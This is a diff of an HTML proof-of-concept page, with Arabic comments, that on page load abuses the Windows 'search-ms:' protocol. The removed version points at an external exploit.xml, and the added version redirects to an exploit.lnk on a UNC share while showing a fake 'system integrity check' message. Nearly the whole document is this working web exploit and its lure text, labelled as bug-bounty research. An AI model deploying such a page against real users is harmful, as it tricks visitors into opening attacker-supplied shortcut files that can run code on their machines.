@@ -1,25 +1,16 @@
 <!DOCTYPE html>
 <html>
-<head>
-    <title>0-Day Research Lab</title>
-</head>
 <body>
-    <h1>تحليل الثغرة المنطقية في بروتوكول البحث</h1>
+    <h1>Security Research - Bounty PoC</h1>
+    <p>جاري فحص سلامة النظام...</p>
+
     <script>
-        // دي مش فيشينج.. ده محاولة لاستغلال ثغرة في طريقة معالجة الويندوز للروابط الخارجية
-        function triggerBug() {
-            // الثغرة هنا إننا بنستخدم "search-ms" ونمرر له رابط XML خارجي
-            // الويندوز بيحاول يعمل "Parsing" للملف ده بصلاحيات الـ System
-            const payload = "search-ms:query=تحديث&subquery=http://127.0.0.1:8888/exploit.xml";
-            
-            // فتح البروتوكول بطريقة الـ Location Bypass
-            const a = document.createElement('a');
-            a.href = payload;
-            a.click();
-        }
-        
-        // تشغيل تلقائي بمجرد الدخول (Zero Click Attempt)
-        window.onload = triggerBug;
+        // هنا إحنا بننادي على الملف اللي إحنا لسه عاملينه شير
+        const local_path = "\\\\127.0.0.1\\Share\\exploit.lnk";
+        const payload = "search-ms:query=Bounty&subquery=" + encodeURIComponent(local_path);
+
+        console.log("🚀 Triggering PoC...");
+        window.location.href = payload;
     </script>
 </body>
 </html>
